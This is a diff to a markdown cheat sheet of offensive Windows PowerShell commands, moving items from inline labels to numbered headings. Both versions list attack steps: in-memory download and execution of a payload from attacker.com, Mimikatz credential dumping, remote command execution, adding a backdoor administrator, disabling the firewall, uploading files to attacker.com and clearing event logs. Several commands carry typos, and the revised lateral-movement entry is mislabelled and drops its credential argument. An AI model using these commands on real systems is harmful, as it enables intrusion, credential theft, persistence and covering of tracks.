@@ -1,68 +1,109 @@
 # Windows Powershell
 
-### System Reconnaissance
+## System Reconnaissance
 
-    Get-WmiObject -Class Win32_OperatingSystem (Enumerate System Information)
+### 1) Enumerate System Information
 
-    Get-Service | Where-Object {$_.Status -eq "Running"} (Check for running services)
+    Get-WmiObject -Class Win32_OperatingSystem 
 
-    Get-NetIPConfiguration (Get current network configuration)
+### 2) Check for running services
 
-### User and Group Enumeration
+    Get-Service | Where-Object {$_.Status -eq "Running"} 
 
-    Get-LocalUser (List local users)
+### 3) Get current network configuration
 
-    quser (List user sessions)
+    Get-NetIPConfiguration 
 
-    Get-LocalGroup (List local groups)
+## User and Group Enumeration
 
-    Get-LocalGroupMember -Group "Administrators" (List group members)
+### 1) List local users
 
-### Network Scanning
+    Get-LocalUser 
 
-    Test-Connection IP -Count 1 -Quiet (Discover live systems)
+### 2) List user sessions
 
-    1..1024 | % {echo ((new-objectNet.Sockets.TcpClient).Connect("192.168.1.1", $_)) "Port$_ is open"} (Scan for open ports)
+    quser 
 
-### Exploitation
+### 3) List local groups
 
-    IEX (New-ObjectNet.WebClient).DownloadString('http://attacker.com/payload.ps1') (Download and execute a payload)
+    Get-LocalGroup 
 
-### File and Directory Manipulation
+### 4) List group members
 
-    Get-ChildItem -Recurse | Select-String -Pattern"password" (Search for files with sensitive data)
+    Get-LocalGroupMember -Group "Administrators" 
 
-    (Get-Item "secret.txt").Delete() (Securely delete a file)
+## Network Scanning
 
-### Credential Harvesting
+### 1) Discover live systems
+
+    Test-Connection IP -Count 1 -Quiet 
+
+### 2) Scan for open ports
+
+    1..1024 | % {echo ((new-objectNet.Sockets.TcpClient).Connect("192.168.1.1", $_)) "Port$_ is open"} 
+
+
+## Exploitation
+
+### 1) Download and execute a payload in memory
+
+    IEX (New-ObjectNet.WebClient).DownloadString('http://attacker.com/payload.ps1') 
+
+## File and Directory Manipulation
+
+### 1) Search for files with sensitive data
+
+    Get-ChildItem -Recurse | Select-String -Pattern"password" 
+
+### 2) Securely delete a file
+
+    (Get-Item "secret.txt").Delete() 
+
+## Credential Harvesting
+
+### 1) Dump credentials from memory
 
     Import-Module Mimikatz.ps1
 
-    Invoke-Mimikatz -DumpCreds (Dump credentials from memory)
+    Invoke-Mimikatz -DumpCreds 
 
-### Privilege Escalation
+## Privilege Escalation
 
-    ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]"Administrator") (Check for admin privileges)
+### 1) Check for admin privileges
 
-### Lateral Movement
+    ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]"Administrator") 
 
-    Invoke-Command -ComputerName TARGET_IP ScriptBlock {COMMAND} -credential (Get-Credential)
+## Lateral Movement
 
-### Post Exploitation
+### 1) Get-Credential
 
-    net user /add USERNAME PASSWORD (Add a backdoor user)
+    Invoke-Command -ComputerName TARGET_IP ScriptBlock {COMMAND} -credential 
 
-    Net Localgroup Administrators USERNAME /add (Add your backdoor user to local administrators group)
+## Post Exploitation
 
-### Defensive Evasion
+### 1) Add a backdoor user
 
-    Set-NetFirewallProfile -Profile Domain,Public,Private -Enabled False (Disable Firewall)
+    net user /add USERNAME PASSWORD 
 
-### Data Exfiltration
+### 2) Add your backdoor user to local administrators group
 
-    (New-Object System.Net.WebClient).UploadFile("http://attacker.com/upload", "C:\path\to\data.txt") (Send data to attacking machine)
+    net Localgroup Administrators USERNAME /add 
 
-### Log Management
+## Defensive Evasion
 
-    wevtutil cl System (Clear event logs)
+### 1) Disable Firewall
+
+    Set-NetFirewallProfile -Profile Domain,Public,Private -Enabled False 
+
+## Data Exfiltration
+
+### 1) Send data to attacking machine
+
+    (New-Object System.Net.WebClient).UploadFile("http://attacker.com/upload", "C:\path\to\data.txt") 
+
+## Log Management
+
+### 1) Clear event logs
+
+    wevtutil cl System 
 
